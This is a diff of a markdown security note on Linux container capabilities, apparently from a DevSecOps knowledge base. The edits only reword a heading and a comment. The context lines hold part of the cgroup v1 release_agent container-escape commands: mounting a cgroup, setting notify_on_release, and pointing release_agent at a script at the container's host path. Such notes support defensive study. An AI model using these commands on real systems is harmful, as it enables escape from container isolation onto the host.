@@ -1,7 +1,7 @@
 ---
 title: "Container Capabilities"
 created: 2026-03-11
-updated: 2026-12-24
+updated: 2026-12-25
 type: concept
 tags: [concept, containers, devsecops, exploitation, linux]
 ---
@@ -21,7 +21,7 @@ capsh --decode=00000000a80425fb            # decode on your own machine
 | `00000000a80425fb` | Docker default: 14 capabilities, no `CAP_SYS_ADMIN` |
 | `000001ffffffffff` | Everything: privileged container (kernel 5.9 and later) |
 
-Capabilities worth stopping at:
+Capabilities that can lead to an escape:
 
 | Capability | Why it matters |
 |------------|----------------|
@@ -56,7 +56,7 @@ Kernels fixed for **CVE-2022-0492** refuse the write unless the writer holds `CA
 mkdir /tmp/v1 && mount -t cgroup -o rdma cgroup /tmp/v1 && mkdir /tmp/v1/job
 # Ask the kernel to run release_agent once the child cgroup is empty
 echo 1 > /tmp/v1/job/notify_on_release
-# Find where the container's file system lives on the host (overlayfs upperdir)
+# Read the overlayfs upperdir: the host path of this container's writable layer
 host_path=`sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab`
 # Point release_agent at our script, using the host's view of the path
 echo "$host_path/release.sh" > /tmp/v1/release_agent
